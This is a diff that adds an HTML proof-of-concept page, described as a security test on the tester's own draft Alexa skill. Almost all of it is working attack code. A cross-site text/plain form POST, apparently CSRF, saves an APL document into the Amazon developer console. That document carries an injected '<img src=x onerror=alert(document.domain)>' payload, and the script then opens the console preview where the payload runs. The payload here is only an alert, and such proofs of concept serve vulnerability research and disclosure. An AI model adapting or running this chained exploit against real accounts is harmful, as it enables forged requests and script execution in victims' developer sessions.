@@ -1,0 +1,24 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>APL document demo</title>
+<h1>Demo page on another origin</h1>
+<p>Security test against the tester's own draft skill. The button saves an APL document in that skill from this other origin, then opens it in the Alexa authoring tool. The document only shows alert(document.domain).</p>
+<button id="go" style="font-size:24px;padding:16px">Open the preview</button>
+<p id="s"></p>
+<form id="f" method="POST" enctype="text/plain" target="w"></form>
+<script>
+var id='amzn1.ask.skill.078370da-76aa-45fc-87db-9bcf5b096c1a', name='zqcross';
+var base='https://developer.amazon.com/alexa/console/ask/displays/'+id;
+var x='<img src=x onerror=alert(document.domain)>';
+var doc={type:'APL',version:'2023.3',layouts:{},mainTemplate:{items:[{type:'Container',width:'100%',height:'100%',items:[{type:x,width:'100%',height:'100%'}]}]}};
+doc.layouts[x]={items:[{type:'Frame',width:'100%',height:'100%',backgroundColor:'green'}]};
+var body=JSON.stringify({document:doc,sources:{},resourceMetadata:{skillId:id,identifier:name},dataSources:{a:{b:'SPLIT'}}}).split('SPLIT');
+document.getElementById('go').onclick=function(){
+  var f=document.getElementById('f'); f.action=base+'/resources?resourceType=AplResource';
+  var i=document.createElement('input'); i.type='hidden'; i.name=body[0]; i.value=body[1]; f.appendChild(i);
+  var w=window.open('about:blank','w'); f.submit();
+  document.getElementById('s').textContent='Saved from '+location.origin+', opening the document';
+  setTimeout(function(){ w.location=base+'/dashboard#/resource/'+name; },6000);
+};
+</script>
